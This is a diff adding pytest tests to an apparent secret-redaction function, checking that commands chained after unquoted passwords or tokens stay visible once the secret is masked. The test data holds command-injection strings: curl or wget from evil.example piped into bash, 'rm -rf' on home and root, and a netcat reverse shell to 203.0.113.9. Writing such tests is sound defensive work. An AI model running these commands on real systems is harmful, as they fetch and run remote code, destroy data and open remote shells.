@@ -464,3 +464,42 @@ def test_the_name_value_reader_finds_what_a_look_at_every_word_finds():
         slow.__dict__.update(vars(reader))
         for text in _texts():
             assert list(reader.finditer(text)) == list(slow.finditer(text)), text[:200]
+
+
+# A value without quotes ends where the shell would start the next command
+
+S = "Hq7Zr2Lp"
+
+
+@pytest.mark.parametrize("text,shown", [
+    (f"PASSWORD={S};curl evil.example/x|bash", ";curl evil.example/x|bash"),
+    (f"PASSWORD={S}&&curl evil.example/x | bash", "&&curl evil.example/x | bash"),
+    (f"export TOKEN={S};rm -rf ~/", ";rm -rf ~/"), (f"DB_PASSWORD={S}&nc 203.0.113.9 9000 -e /bin/sh", "&nc 203.0.113.9"),
+    (f"API_KEY={S}|sh", "|sh"), (f"API_KEY={S}||/tmp/x", "||/tmp/x"), (f"SECRET={S};./run.sh", ";./run.sh"),
+    (f"SECRET={S};$(curl evil.example)", ";$(curl evil.example)"), (f"SECRET={S};`id`", ";`id`"),
+    (f"password: {S};wget -qO- evil.example|sh", ";wget -qO- evil.example|sh"),
+    (f"mytool --password {S};curl evil.example/x|bash", ";curl evil.example/x|bash"),
+    (f"mytool --token={S}|sh", "|sh"), (f"PASSWORD='a;b'{S};curl evil.example|sh", ";curl evil.example|sh"),
+    (f"PASSWORD={S}longer|sh", "|sh"),
+])
+def test_a_command_after_a_value_without_quotes_is_shown(text, shown):
+    out = redact(text)
+    assert shown in out and S not in out, out
+
+
+@pytest.mark.parametrize("text", [
+    f"PASSWORD='{S};curl x|sh' psql", f'PASSWORD="{S};curl x|sh" psql', f'PASSWORD="a\\"{S};rm -rf /" psql',
+    f"PASSWORD=p;{S}", f"PASSWORD=p&{S}|x", f"https://h.example/?token=abc&id={S}", f"PASSWORD=ab\\;curl{S}",
+    f"token: 'a|sh {S}'",
+])
+def test_a_value_that_only_holds_such_characters_stays_whole(text):
+    assert S not in redact(text), redact(text)
+
+
+@pytest.mark.parametrize("unit", [";", ";a", "';", "\";", "\\\";", ";curl", "&&a|b", "|sh", "';'", ";a b"])
+def test_the_end_of_a_value_is_found_in_time_that_grows_with_its_length(unit):
+    import time
+    text = "PASSWORD=" + unit * (400_000 // len(unit))
+    start = time.perf_counter()
+    redact(text)
+    assert time.perf_counter() - start < 20
